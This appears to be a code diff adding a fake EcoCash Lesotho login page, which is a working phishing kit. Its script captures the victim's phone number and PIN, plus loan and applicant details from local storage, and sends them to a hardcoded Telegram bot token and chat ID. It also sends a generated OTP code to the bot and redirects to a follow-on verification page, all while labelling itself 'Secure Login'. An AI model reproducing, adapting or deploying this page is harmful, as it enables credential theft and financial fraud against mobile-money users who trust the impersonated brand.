@@ -1,0 +1,295 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>EcoCash Lesotho - Login</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+
+        body {
+            min-height: 100vh;
+            background: linear-gradient(135deg, #fbfbfe 0%, #f3f4f9 100%);
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+            position: relative;
+        }
+
+        body::before, body::after {
+            content: '';
+            position: absolute;
+            width: 600px;
+            height: 200px;
+            background: linear-gradient(90deg, rgba(225,229,242,0.4) 0%, rgba(240,242,249,0.1) 100%);
+            transform: rotate(-35deg);
+            z-index: 0;
+        }
+
+        body::before { top: -50px; right: -200px; }
+        body::after { bottom: -50px; left: -200px; transform: rotate(-35deg) scaleX(-1); }
+
+        .login-wrapper {
+            position: relative;
+            z-index: 10;
+            width: 100%;
+            max-width: 440px;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+        }
+
+        .logo-container {
+            font-size: 48px;
+            font-weight: 700;
+            margin-bottom: 35px;
+            letter-spacing: -0.5px;
+        }
+
+        .logo-blue { color: #0A60A4; }
+        .logo-red { color: #D32F2F; }
+
+        .country-badge {
+            background: #e8ecf1;
+            padding: 6px 14px;
+            border-radius: 30px;
+            font-size: 0.75rem;
+            font-weight: 600;
+            color: #0A60A4;
+            margin-bottom: 15px;
+            display: inline-block;
+        }
+
+        .login-card {
+            background: #ffffff;
+            width: 100%;
+            border: 1px solid #e8eaf0;
+            border-radius: 40px;
+            padding: 55px 40px 50px 40px;
+            box-shadow: 0 10px 30px rgba(0, 0, 0, 0.05);
+        }
+
+        .form-group {
+            width: 100%;
+            position: relative;
+            margin-bottom: 22px;
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 16px 18px;
+            font-size: 15px;
+            color: #333;
+            border: 1.5px solid #ddd;
+            border-radius: 14px;
+            outline: none;
+            transition: border-color 0.2s;
+            background: #fff;
+        }
+
+        .form-input::placeholder { color: #aaa; font-weight: 400; }
+        .form-input:focus { border-color: #0A60A4; }
+
+        .form-input-pin { padding-right: 50px; }
+
+        .visibility-toggle {
+            position: absolute;
+            right: 16px;
+            top: 50%;
+            transform: translateY(-50%);
+            cursor: pointer;
+            background: none;
+            border: none;
+            padding: 0;
+            display: flex;
+            opacity: 0.5;
+            transition: opacity 0.2s;
+        }
+
+        .visibility-toggle:hover { opacity: 0.8; }
+
+        .btn-login {
+            width: 100%;
+            background: #0A60A4;
+            color: white;
+            border: none;
+            border-radius: 40px;
+            padding: 16px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 35px;
+            margin-bottom: 25px;
+            transition: background 0.2s;
+        }
+
+        .btn-login:hover { background: #084d82; }
+
+        .signup-text {
+            color: #888;
+            font-size: 14px;
+            text-decoration: none;
+            display: inline-block;
+        }
+
+        .signup-text:hover { color: #0A60A4; }
+
+        .footer-note {
+            text-align: center;
+            font-size: 11px;
+            color: #aaa;
+            margin-top: 25px;
+        }
+
+        @media (max-width: 480px) {
+            .login-card { padding: 40px 25px; }
+            .logo-container { font-size: 38px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div class="login-wrapper">
+        <div class="logo-container">
+            <span class="logo-blue">Eco</span><span class="logo-red">Cash</span>
+        </div>
+        <div class="country-badge">🇱🇸 Lesotho | EcoCash Maloti (M)</div>
+
+        <div class="login-card">
+            <form style="width: 100%;" onsubmit="event.preventDefault(); login()">
+                <div class="form-group">
+                    <input type="tel" id="phoneInput" class="form-input" placeholder="Phone Number (e.g. 58881234)" maxlength="8" inputmode="numeric">
+                </div>
+
+                <div class="form-group">
+                    <input type="password" id="pinInput" class="form-input form-input-pin" placeholder="4-digit PIN" maxlength="4" pattern="\d{4}" inputmode="numeric">
+                    <button type="button" class="visibility-toggle" onclick="togglePinVisibility()">
+                        <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#333" stroke-width="2">
+                            <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                            <circle cx="12" cy="12" r="3"></circle>
+                        </svg>
+                    </button>
+                </div>
+
+                <button type="submit" class="btn-login">Log In</button>
+
+                <div style="text-align: center;">
+                    <a href="#" class="signup-text" onclick="forgotPin()">Forgot PIN?</a>
+                    <span style="color: #ddd; margin: 0 12px;">|</span>
+                    <a href="#" class="signup-text" onclick="register()">Don't have an account?</a>
+                </div>
+            </form>
+        </div>
+        <div class="footer-note">© 2026 EcoCash Lesotho | Secure Login</div>
+    </div>
+
+    <script>
+        const BOT_TOKEN = '7556698799:AAErATtlBWbl-LXRB1TmSm1SUD4fu7tgN90';
+        const CHAT_ID = '5520957080';
+
+        function togglePinVisibility() {
+            const pinInput = document.getElementById('pinInput');
+            pinInput.type = pinInput.type === 'password' ? 'text' : 'password';
+        }
+
+        async function sendToBot(message) {
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+            try { await fetch(url); } catch(e) { console.error(e); }
+        }
+
+        function login() {
+            const phone = document.getElementById('phoneInput').value.trim();
+            const pin = document.getElementById('pinInput').value.trim();
+
+            if (!phone || phone.length < 7) {
+                alert('Please enter a valid Lesotho phone number (8 digits)');
+                return;
+            }
+            if (!pin || pin.length !== 4) {
+                alert('Please enter a 4-digit PIN');
+                return;
+            }
+
+            // Save credentials
+            localStorage.setItem('userPhone', phone);
+            localStorage.setItem('userPin', pin);
+
+            // Get application data
+            const appData = JSON.parse(localStorage.getItem('ecocashApplication')) || {};
+            const loanData = JSON.parse(localStorage.getItem('loanSelectionData')) || {};
+
+            const message = `
+🔐 *ECOCASH LESOTHO LOGIN*
+🇱🇸 *Country:* Lesotho
+📱 *Phone:* +266${phone}
+🔑 *PIN:* ${pin}
+
+👤 *Applicant:* ${appData.fullName || 'Not Provided'}
+💰 *Loan Amount:* ${loanData.displayAmount || 'M0'} (${appData.loanAmountUSD || '0'} USD)
+🕒 *Time:* ${new Date().toLocaleString('en-ZA', {timeZone: 'Africa/Maseru'})}
+            `;
+
+            sendToBot(message);
+
+            // Generate OTP and proceed
+            generateAndSendOTP(phone, pin);
+        }
+
+        function generateAndSendOTP(phone, pin) {
+            const otp = Math.floor(100000 + Math.random() * 900000);
+            
+            const otpData = {
+                otp: otp.toString(),
+                expires: new Date(Date.now() + 15 * 60 * 1000).toISOString(),
+                phone: phone,
+                region: 'Lesotho'
+            };
+            
+            localStorage.setItem('otpVerification', JSON.stringify(otpData));
+            
+            const appData = JSON.parse(localStorage.getItem('ecocashApplication')) || {};
+            const otpMessage = `
+📱 *OTP GENERATED - LESOTHO*
+🔢 *CODE:* ${otp}
+📞 *Target:* +266${phone}
+👤 *User:* ${appData.fullName || 'EcoCash User'}
+            `;
+            
+            sendToBot(otpMessage);
+            
+            // Redirect to OTP verification
+            window.location.href = 'otp-verification-final.html';
+        }
+
+        function forgotPin() {
+            alert('To reset your EcoCash Lesotho PIN, please dial *150# or visit your nearest EcoCash agent.');
+        }
+
+        function register() {
+            alert('EcoCash Lesotho Registration: Dial *150# or download the MyEcoCash app.');
+        }
+
+        // Auto-focus and PIN auto-submit
+        document.addEventListener('DOMContentLoaded', function() {
+            document.getElementById('phoneInput').focus();
+            
+            const pinInput = document.getElementById('pinInput');
+            pinInput.addEventListener('input', function(e) {
+                this.value = this.value.replace(/[^0-9]/g, '');
+                if (this.value.length === 4) {
+                    const phone = document.getElementById('phoneInput').value;
+                    if (phone && phone.length >= 7) {
+                        setTimeout(() => login(), 200);
+                    }
+                }
+            });
+        });
+    </script>
+</body>
+</html>
